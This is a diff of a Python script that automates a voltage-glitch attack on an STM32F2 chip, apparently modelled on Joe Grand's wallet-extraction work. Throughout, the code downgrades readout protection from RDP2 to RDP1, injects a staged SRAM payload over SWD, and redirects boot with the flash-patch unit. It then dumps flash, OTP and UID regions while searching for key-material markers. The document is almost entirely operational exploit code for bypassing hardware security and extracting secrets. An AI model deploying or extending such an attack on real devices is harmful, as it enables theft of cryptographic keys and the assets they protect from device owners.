@@ -25,15 +25,117 @@ Env: EXT_MIN(19200) EXT_MAX(19450) REPEAT(11) OFF_MS(200) MAXSHOTS(6000)
 import os, sys, time, struct, gc, glob, fcntl, zlib
 import chipwhisperer as cw
 import serial, swd
+try: import vxi11
+except Exception: vxi11=None
 from serialfind import find_ftdi
 
 HERE=os.path.dirname(os.path.abspath(__file__))
 PAYLOAD=os.path.join(HERE,'bin','payload_f2.bin')
 SRAM=0x20000000; OPTCR=0x40023C14; FP_CTRL=0xE0002000
-EXT_MIN=int(os.environ.get('EXT_MIN','19200')); EXT_MAX=int(os.environ.get('EXT_MAX','19450'))
+EXT_MIN=int(os.environ.get('EXT_MIN','19700')); EXT_MAX=int(os.environ.get('EXT_MAX','20500'))  # VCAP@0.6V anchor: land confirmed 20100 (2026-11-30)
 REPEAT=int(os.environ.get('REPEAT','11')); OFF_MS=float(os.environ.get('OFF_MS','200'))
 MAXSHOTS=int(os.environ.get('MAXSHOTS','6000')); NRST='tio4'
 CMD_READCRC=0x04
+
+# ---- stage-dependent mux feed control via the Pico EN line ----
+#   feed CUT  (EN high) -> VCAP drops on power-off -> CLEAN POR for the downgrade glitch
+#   feed HELD (EN low)  -> VCAP holds ~1.16V through the blip -> SRAM REMANENCE (cap replacement)
+USE_FEED = os.environ.get('USE_FEED','1')=='1'
+USE_SIGLENT = os.environ.get('USE_SIGLENT','1')=='1'   # Siglent TRIG OUT -> tio3 anchor (nRST/VCAP edge)
+SIG_IP = os.environ.get('SIG_IP','10.11.13.220')
+_sig=None
+def _sigdev():
+    global _sig
+    if _sig is None:
+        if vxi11 is None: raise SystemExit('[!] USE_SIGLENT but python-vxi11 missing')
+        _sig=vxi11.Instrument(SIG_IP)
+        _sig.write('C1:TRA ON'); _sig.write('C1:VDIV 500MV'); _sig.write('C1:CPL D1M'); _sig.write('C1:OFST -1V')
+        _sig.write('C2:TRA ON'); _sig.write('C2:VDIV 1V');    _sig.write('C2:CPL D1M'); _sig.write('C2:OFST -1.65V')
+        _sig.write('TDIV 200US')
+    return _sig
+def sig_anchor(src):
+    # 'vcap' = C1 rising @0.6V (POR downgrade); 'nrst' = C2 rising @1.5V (feed-held re-glitch)
+    if not USE_SIGLENT: return
+    s=_sigdev()
+    ch,want = ('C1',0.6) if src=='vcap' else ('C2',1.5)
+    s.write(f'{ch}:TRSL POS'); s.write(f'TRSE EDGE,SR,{ch},HT,OFF'); s.write(f'{ch}:TRLV {want}V')
+    time.sleep(0.2)
+    # read back TRLV - the bare/again-documented silent no-op leaves it at 0V -> anchor never fires
+    try: got=float(s.ask(f'{ch}:TRLV?').strip().split()[-1].rstrip('V'))
+    except Exception: got=None
+    if got is None or abs(got-want)>0.1:
+        raise SystemExit(f'[!] Siglent {ch}:TRLV set {want}V but read back {got} -> trigger level wrong, abort')
+    print(f'[.] Siglent anchor = {src} {ch}@{got}V ({s.ask("TRSE?").strip()})',flush=True)
+def sig_arm():
+    # re-arm SINGLE each shot so TRIG OUT fires exactly once on the next edge
+    if not USE_SIGLENT: return
+    _sigdev().write('TRMD SINGLE'); time.sleep(0.09)
+_pser=None
+def _pico():
+    global _pser
+    if _pser is not None: return _pser
+    import subprocess
+    for p in sorted(glob.glob('/dev/ttyACM*')):
+        vv=subprocess.run(['bash','-c',f'udevadm info -q property -n {p} 2>/dev/null|grep -i ID_VENDOR_ID'],
+                          capture_output=True,text=True).stdout
+        if '2e8a' in vv.lower():
+            _pser=serial.Serial(p,115200,timeout=0.6); time.sleep(0.3)
+            _pser.reset_input_buffer(); _pser.write(b'm'); time.sleep(0.15)
+            ack=_pser.read_until(bytes([10])).strip()
+            if b'MODE=MAN' not in ack:                 # must confirm MANUAL or '1'/'0' are meaningless
+                raise SystemExit(f'[!] feed(): Pico did not enter MANUAL (ack={ack!r}) - abort')
+            return _pser
+    raise SystemExit('[!] feed(): Pico not found - abort (dump depends on known feed state)')
+def feed(cut):
+    if not USE_FEED: return
+    s=_pico()
+    s.reset_input_buffer(); s.write(b'1' if cut else b'0'); s.flush(); time.sleep(0.12)
+    ack=s.read_until(bytes([10])).strip(); want=b'EN=1' if cut else b'EN=0'
+    if want not in ack:                               # a silent/empty ack would read as success otherwise
+        raise SystemExit(f"[!] feed({'CUT' if cut else 'HELD'}): bad ack {ack!r} - abort")
+    print(f"[.] feed {'CUT (EN high, clean POR)' if cut else 'HELD (EN low, SRAM hold)'} -> "
+          f"{ack.decode(errors='replace')}",flush=True)
+def boot0(high):
+    # BOOT0 via the Pico (USB-powered): HOLDS through the blip, unlike the CW tio1 which
+    # drooped to 0V and recovered slowly -> flash-boot instead of SRAM-boot.
+    if not USE_FEED: return
+    s=_pico()
+    s.reset_input_buffer(); s.write(b'H' if high else b'L'); s.flush(); time.sleep(0.1)
+    ack=s.read_until(bytes([10])).strip(); want=b'B0=1' if high else b'B0=0'
+    if want not in ack:
+        raise SystemExit(f"[!] boot0({'HIGH' if high else 'LOW'}): bad ack {ack!r} - abort")
+    print(f"[.] BOOT0 {'HIGH (SRAM boot)' if high else 'LOW (flash boot)'} -> {ack.decode(errors='replace')}",flush=True)
+def boot1(high):
+    # BOOT1 via the Pico GP13 (USB-powered, holds through the blip). Mirrors boot0().
+    #   BOOT0 high + BOOT1 HIGH  = SRAM boot (Grand stage1/stage4 need this)
+    #   BOOT0 high + BOOT1 LOW   = system bootloader
+    # NOTE: only effective once the physical GP13 -> PB2/pad 28 wire is moved OFF the board
+    # jumper. While the jumper is in, pad 28 is governed by the jumper, not GP13.
+    if not USE_FEED: return
+    s=_pico()
+    s.reset_input_buffer(); s.write(b'J' if high else b'K'); s.flush(); time.sleep(0.1)
+    ack=s.read_until(bytes([10])).strip(); want=b'B1=1' if high else b'B1=0'
+    if want not in ack:
+        raise SystemExit(f"[!] boot1({'HIGH' if high else 'LOW'}): bad ack {ack!r} - abort")
+    print(f"[.] BOOT1 {'HIGH (SRAM boot)' if high else 'LOW (bootloader)'} -> {ack.decode(errors='replace')}",flush=True)
+
+# --- in-situ BOOT1 (PB2) readback over SWD -------------------------------------------
+#   Only possible while the DP is OPEN (after a downgrade land -> RDP1). At RDP2 the DP
+#   is fused off and PB2 cannot be read at all. Enables the GPIOB clock then samples
+#   GPIOB_IDR bit2. Call right after land_rdp1() to measure BOOT1 IN the attack context.
+RCC_AHB1ENR=0x40023830; GPIOB_MODER=0x40020400; GPIOB_PUPDR=0x4002040C; GPIOB_IDR=0x40020410
+def read_boot1():
+    if _dev is None: print('[!] read_boot1: no SWD device (DP closed/RDP2) - skip',flush=True); return None
+    try:
+        _dev.set_mem32(RCC_AHB1ENR, _dev.get_mem32(RCC_AHB1ENR)|(1<<1)); time.sleep(0.01)
+        mode=(_dev.get_mem32(GPIOB_MODER)>>4)&3; pupd=(_dev.get_mem32(GPIOB_PUPDR)>>4)&3
+        vals=[(_dev.get_mem32(GPIOB_IDR)>>2)&1 for _ in range(6)]
+        lvl='LOW(0)' if set(vals)=={0} else 'HIGH(1)' if set(vals)=={1} else 'UNSTABLE'
+        print(f'[.] BOOT1(PB2) in-situ: IDR bit2={vals} -> {lvl}  '
+              f'(MODER={mode}{"=INPUT" if mode==0 else ""} PUPDR={pupd})',flush=True)
+        return lvl
+    except Exception as e:
+        print(f'[!] read_boot1 failed: {type(e).__name__}: {e}',flush=True); return None
 
 # storage sectors + OTP entropy block3 + UID (Joe Grand's F2 notebook targets)
 REGIONS=[('storage_s2',0x08008000,0x4000),
@@ -85,11 +187,15 @@ def rdreg(n):
 
 def land_rdp1(scope):
     g=scope.glitch
+    sig_anchor('vcap')                          # Siglent triggers on VCAP-rise -> TRIG OUT -> tio3
+    ntrig=0                                     # how many shots actually fired the anchor
     for shot in range(1,MAXSHOTS+1):
         ext=EXT_MIN+((shot-1)%(EXT_MAX-EXT_MIN+1))
         setattr(scope.io,NRST,'high_z'); scope.io.target_pwr=False; time.sleep(OFF_MS/1000.)
+        sig_arm()                               # re-arm Siglent SINGLE so TRIG OUT fires on this POR
         g.ext_offset=ext; scope.arm(); scope.io.target_pwr=True
-        try: scope.capture()
+        try:
+            if not scope.capture(): ntrig+=1    # capture()==False -> trigger fired
         except Exception: pass
         time.sleep(0.03)
         rdp=None
@@ -97,9 +203,9 @@ def land_rdp1(scope):
             try: rdp=rdp_of()
             except Exception: rdp=None
         if rdp==0xff:
-            print(f'[+] RDP1 LANDED shot#{shot} ext={ext} ({ext/100:.2f}us)',flush=True); return
-        if shot%50==0: print(f'    ...{shot} shots',flush=True)
-    raise SystemExit('did not land RDP1')
+            print(f'[+] RDP1 LANDED shot#{shot} ext={ext} ({ext/100:.2f}us) trig={ntrig}/{shot}',flush=True); return
+        if shot%50==0: print(f'    ...{shot} shots  trig={ntrig}/{shot}',flush=True)
+    raise SystemExit(f'did not land RDP1 (trig={ntrig}/{MAXSHOTS} fired)')
 
 # ---- UART command protocol (payload stage2) ----
 def ser_open():
@@ -133,6 +239,9 @@ def read_data(ser, addr, length, block=256):
 
 def main():
     payload=open(PAYLOAD,'rb').read()
+    cap_marker='/tmp/opencode/CAPS_ON'
+    try: os.remove(cap_marker)          # stale marker from a previous run
+    except OSError: pass
     print(f'[+] payload_f2.bin {len(payload)}B  regions: '+', '.join(f'{n}@{a:#x}' for n,a,l in REGIONS),flush=True)
     scope=cw.scope(); scope.clock.clkgen_freq=100e6
     for _ in range(30):
@@ -150,8 +259,11 @@ def main():
     scope.io.target_pwr=True; time.sleep(0.3)
 
     # (1) downgrade glitch -> RDP1
+    feed(cut=True)                       # feed CUT -> VCAP drops -> clean POR for the downgrade
+    boot0(high=True)                     # BOOT0 HIGH (Pico-held) through downgrade + blip -> SRAM boot
     print('[.] (1) downgrade glitch -> RDP1 ...',flush=True)
     land_rdp1(scope)
+    read_boot1()                         # in-situ BOOT1(PB2) measurement (DP open @ RDP1)
     # (2) load payload to SRAM via SWD
     for i in range(0,len(payload),4):
         _dev.set_mem32(SRAM+i, struct.unpack('<I', payload[i:i+4].ljust(4,b'\0'))[0])
@@ -166,19 +278,90 @@ def main():
     print(f'[+] (3) stage1 ran: FP_CTRL=0x{fpc:08x} (EN={fpc&1})  RDP=0x{rdp:02x}',flush=True)
     if not (fpc&1 and rdp==0xff):
         print('[!] FPB not armed / RDP lost - abort'); return
-    # (4) The FPB FlashPatch remap is SUPPRESSED while the core is in debug (DEBUGEN=1).
-    #     Clear DEBUGEN + any vector catch, THEN fully detach the DP, so the flash-boot
-    #     reset-vector fetch is actually remapped into stage2 (Joe Grand runs debugger-closed).
+    # (3.5) BENCH PAUSE - fit the VCAP CAP JUMPERS NOW (user's plan, 2026-11-16):
+    #       power is held, so SRAM, the RDP1 latch and the FPB all stay live.
+    #       Caps fitted here give SRAM remanence through the downgrade2 power
+    #       blips (Grand's flow). Resume on the CAPS_ON marker file.
+    if USE_FEED:
+        # the external feed replaces the cap jumpers: switch to feed HELD so VCAP
+        # stays up through the downgrade-2 blip and SRAM survives.
+        feed(cut=False)                  # EN low -> VCAP holds ~1.16V -> SRAM remanence
+        print('[.] feed HELD as SRAM hold (cap jumpers not needed) - continuing',flush=True)
+    else:
+        print('\n' + '='*66, flush=True)
+        print('>>> BENCH: FIT THE CAP JUMPERS NOW (power held) <<<', flush=True)
+        print('>>> then create /tmp/opencode/CAPS_ON to resume  <<<', flush=True)
+        print('='*66 + '\n', flush=True)
+        t0=time.time()
+        while not os.path.exists(cap_marker):
+            time.sleep(2)
+            if time.time()-t0>1800:
+                print('[!] 30min timeout - proceeding WITHOUT caps',flush=True); break
+        print('[.] caps marker seen (or timeout) - continuing',flush=True)
+    # (4) GRAND'S downgrade2 (faithful): a brief power BLIP (his rig: 1.5ms)
+    #     with the SAME glitch re-applied, BOOT0 high. The payload rides through
+    #     the blip in SRAM; the chip re-boots; dead-BOOT1 => SRAM boot => payload
+    #     stage1 executes DIRECTLY on this glitched boot (arms FPB + greets on
+    #     UART - his success oracle, >5 bytes back). This second glitched boot is
+    #     what his flash reads ride on: flash-boot after it sees RDP1 access.
+    #     Clear DEBUGEN cleanly first (jlink.close() equivalent), never touch
+    #     SWD again after this point.
+    print('[.] (4) downgrade2: blip + same-glitch loop until stage1 greets ...',flush=True)
     _dev.set_mem32(0xE000EDFC,0)             # DEMCR = 0 (no vector catch)
-    _dev.set_mem32(0xE000EDF0,0xA05F0000)    # DHCSR: clear C_DEBUGEN (+ C_HALT) with DBGKEY
+    _dev.set_mem32(0xE000EDF0,0xA05F0000)    # DHCSR: clear C_DEBUGEN with DBGKEY
     time.sleep(0.02)
-    print('[.] (4) cleared DEBUGEN; releasing debugger (DP detach) ...',flush=True)
     swd_release()
+    ser=ser_open(); ser.timeout=0.12       # fast 0x55 greet probes; restored to 1.0 before the dump reads
+    REPEAT2=int(os.environ.get('G_REPEAT2',str(REPEAT)))   # blip re-glitch strength (0 = NO re-glitch)
+    g.repeat=max(REPEAT2,1)
+    E2MIN=int(os.environ.get('G_EXT2_MIN',str(EXT_MIN)))   # re-glitch window: with the feed HELD, VCAP
+    E2MAX=int(os.environ.get('G_EXT2_MAX',str(EXT_MAX)))   # is already up -> real window is early (~19000-20000)
+    _span=E2MAX-E2MIN+1
+    SHOTS2=max(int(os.environ.get('G_SHOTS2','120')), _span)   # >= span so one full pass covers the window
+    if E2MIN==EXT_MIN and E2MAX==EXT_MAX:
+        print('[!] WARNING: re-glitch window == land window. With USE_FEED the feed-held VCAP is '
+              'already up -> set G_EXT2_MIN/MAX to the EARLY window (~19000-20100), not 133k.',flush=True)
+    print(f'[.] blip re-glitch: window {E2MIN}-{E2MAX} (span {_span}), {SHOTS2} shots/blip, '
+          f'repeat={REPEAT2}{" = NONE" if REPEAT2==0 else ""}',flush=True)
+    scope.io.tio1=True                       # BOOT0 high -> SRAM boot (dead BOOT1)
+    landed=False; best=b''
+    _blips=[float(x)/1000. for x in os.environ.get('G_BLIPS','1.5,3,5,10,20,30').split(',') if x.strip()]
+    for blip in _blips:
+        ntrig=0
+        for shot in range(1,SHOTS2+1):
+            ext=E2MIN+((shot-1)%(E2MAX-E2MIN+1))
+            setattr(scope.io,NRST,'high_z')
+            scope.io.target_pwr=False; time.sleep(blip)
+            if REPEAT2>0:
+                g.ext_offset=ext; scope.arm()      # re-glitch during the reboot (skipped if G_REPEAT2=0)
+            scope.io.target_pwr=True
+            try:
+                if REPEAT2>0 and not scope.capture(): ntrig+=1   # False = trigger fired
+            except Exception: pass
+            time.sleep(0.25)
+            greet=b''
+            for _ in range(4):
+                ser.reset_input_buffer(); ser.write(b'\x55'); ser.flush(); time.sleep(0.05)
+                greet+=ser.read(64)
+                if b'stage 1' in greet: break
+            if len(greet)>len(best): best=greet
+            if b'stage 1' in greet:
+                print(f'[+] *** STAGE1 ALIVE *** blip={blip*1000:.1f}ms shot#{shot} '
+                      f'ext={ext} trig={ntrig}/{shot} greet={greet!r}',flush=True)
+                landed=True; break
+        print(f'    blip {blip*1000:.1f}ms: trig {ntrig}/{SHOTS2}, best={best!r}',flush=True)
+        if landed: break
+    if not landed:
+        print('[!] stage1 never greeted. With feed HELD, SRAM loss is the LEAST likely cause. '
+              'Check in order: (1) re-glitch window - feed-held VCAP is already up, so the real '
+              'window is ~19000-20000 (set G_EXT2_MIN/MAX), NOT 133k; (2) G_REPEAT2 depth; '
+              '(3) does the blip POR-reset at all (scope NRST pin 7).',flush=True)
+        boot0(high=True); return   # restore BOOT0 HIGH via Pico GP12 (tio1 is disconnected)
     # (5) BOOT0 LOW + NRST -> flash-boot -> FPB redirect -> stage2 -> UART
     print('[.] (5) flash-boot into stage2 (BOOT0 low + NRST) ...',flush=True)
+    boot0(high=False)                    # BOOT0 LOW (Pico) -> flash boot -> FPB redirect -> stage2
     scope.io.tio1=False; time.sleep(0.02)
     setattr(scope.io,NRST,'gpio_low'); time.sleep(0.05); setattr(scope.io,NRST,'high_z'); time.sleep(0.3)
-    ser=ser_open()
     greet=b''
     for _ in range(12):
         ser.reset_input_buffer(); ser.write(b'\x55'); ser.flush(); time.sleep(0.08)
@@ -187,8 +370,9 @@ def main():
     print(f'[+] stage2 greeting: {greet!r}',flush=True)
     if b'stage 2' not in greet:
         print(f'[!] stage2 did not greet (last {greet!r}). BOOT0 low=safe; inspect.',flush=True)
-        scope.io.tio1=True; return
+        boot0(high=True); return   # restore BOOT0 HIGH via Pico GP12 (tio1 is disconnected)
     # (6) dump the target regions over UART
+    ser.timeout=1.0                        # restore full timeout - 256B data reads need it
     os.makedirs(os.path.join(HERE,'dumps'),exist_ok=True)
     for name,addr,length in REGIONS:
         try:
@@ -202,8 +386,8 @@ def main():
                   + (f'  KEYMAT marker 02 00 3C 00 @+0x{mk:x}!' if mk>=0 else ''),flush=True)
         except Exception as e:
             print(f'[!] {name} @0x{addr:08x} failed: {e}',flush=True)
-    scope.io.tio1=True
-    print('[.] done. (BOOT0 restored high.)',flush=True)
+    boot0(high=True)   # restore BOOT0 HIGH via Pico GP12 (tio1 is disconnected -> would leave BOOT0 LOW = flash boot)
+    print('[.] done. (BOOT0 restored HIGH via Pico GP12 - not flash-boot.)',flush=True)
 
 if __name__=='__main__':
     main()
